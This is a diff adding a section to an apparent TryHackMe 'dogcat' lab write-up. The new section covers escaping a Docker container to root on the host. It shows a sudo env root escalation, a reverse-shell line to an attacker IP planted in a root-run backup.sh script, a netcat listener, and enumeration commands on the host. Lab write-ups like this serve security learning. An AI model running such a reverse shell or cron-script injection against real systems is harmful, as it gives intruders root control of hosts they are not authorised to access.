@@ -1,6 +1,6 @@
 ---
 title: "TryHackMe: dogcat — LFI to RCE to Root"
-date: 2026-11-29 15:30:00 +0530
+date: 2026-12-03 15:30:00 +0530
 categories: [TryHackMe, File Inclusion]
 tags: [tryhackme, lfi, rce, log-poisoning, privilege-escalation, docker, burp-suite]
 image:
@@ -12,7 +12,7 @@ description: "A PHP image gallery includes user-controlled files. Abuse the view
 **Platform:** TryHackMe  
 **Category:** File Inclusion → RCE → Privilege Escalation  
 **Difficulty:** Medium  
-**Date:** 2026-11-29
+**Date:** 2026-12-03
 
 ---
 
@@ -204,6 +204,80 @@ nc -lvnp 9002
 
 > *Note: the exact one-liner written into `backup.sh` comes from my own notes
 > and is not reproduced from the official solution.*
+
+### 8. Confirming the pivot and chasing the final flag
+
+Re-running the same escape from a fresh container shell, a listener is set up
+on the attack box first:
+
+```
+ip a
+nc -lvnp 9001
+# Listening on 0.0.0.0 9001
+```
+
+![Attack box network interfaces and a netcat listener started on port 9001](/assets/img/posts/images/tryhackme-dogcat-lfi-to-rce-to-root/15-recon-nc-listener.png)
+
+Back in the container (as `www-data`), the same `sudo -l` misconfiguration is
+confirmed, then `sudo env /bin/bash -i` is used to get a root shell inside the
+container, and the reverse-shell one-liner is appended into `backup.sh`:
+
+```
+www-data@<container-id>:/opt/backups$ sudo -l
+# (root) NOPASSWD: /usr/bin/env
+
+www-data@<container-id>:/opt/backups$ sudo env /bin/bash -i
+root@<container-id>:/opt/backups# cat backup.sh
+#!/bin/bash
+tar cf /root/container/backup/backup.tar /root/container
+bash -i >& /dev/tcp/<attacker-ip>/9001 0>&1
+
+root@<container-id>:/opt/backups# ./backup.sh
+tar: /root/container/backup/backup.tar: Cannot open: No such file or directory
+tar: Error is not recoverable: exiting now
+```
+
+![Root shell inside the container: sudo -l, sudo env /bin/bash -i, and the planted reverse-shell line in backup.sh](/assets/img/posts/images/tryhackme-dogcat-lfi-to-rce-to-root/17-sudo-env-backup-planted.png)
+
+The `tar` error is expected — it's a host-only path — but the scheduled job
+that runs `backup.sh` as root **on the host** still executes the appended
+line, and the listener catches a connection:
+
+```
+Connection received on <host-ip> 59860
+bash: cannot set terminal process group (2757): Inappropriate ioctl for device
+bash: no job control in this shell
+root@dogcat:~#
+```
+
+Note the hostname change from the container's random ID to `dogcat` — this is
+the actual Docker **host**, not the container. Listing the home directory
+turns up a new file and a directory worth digging into:
+
+```
+root@dogcat:~# ls
+container
+flag4.txt
+```
+
+![Host-level root shell (hostname "dogcat"), ls showing "container" and "flag4.txt" in /root](/assets/img/posts/images/tryhackme-dogcat-lfi-to-rce-to-root/18-host-root-flag4-container-dir.png)
+
+`flag4.txt` is the flag picked up at this stage. The `container` directory —
+the same path `backup.sh` tries to archive — looks like it holds the backed-up
+application/container filesystem, so it's the next place to check for
+anything beyond `flag4`:
+
+```
+find /root/container -type f
+grep -ri flag /root/container -r
+docker ps -a
+docker images
+```
+
+*(Enumeration of `/root/container` and any Docker images on the host is still
+in progress — I'll update this section once that's confirmed.)*
+
+![Shell showing /opt/backups contents and container ls output](/assets/img/posts/images/tryhackme-dogcat-lfi-to-rce-to-root/16-shell-container-ls.png)
 
 ## 🧠 Root Cause
 
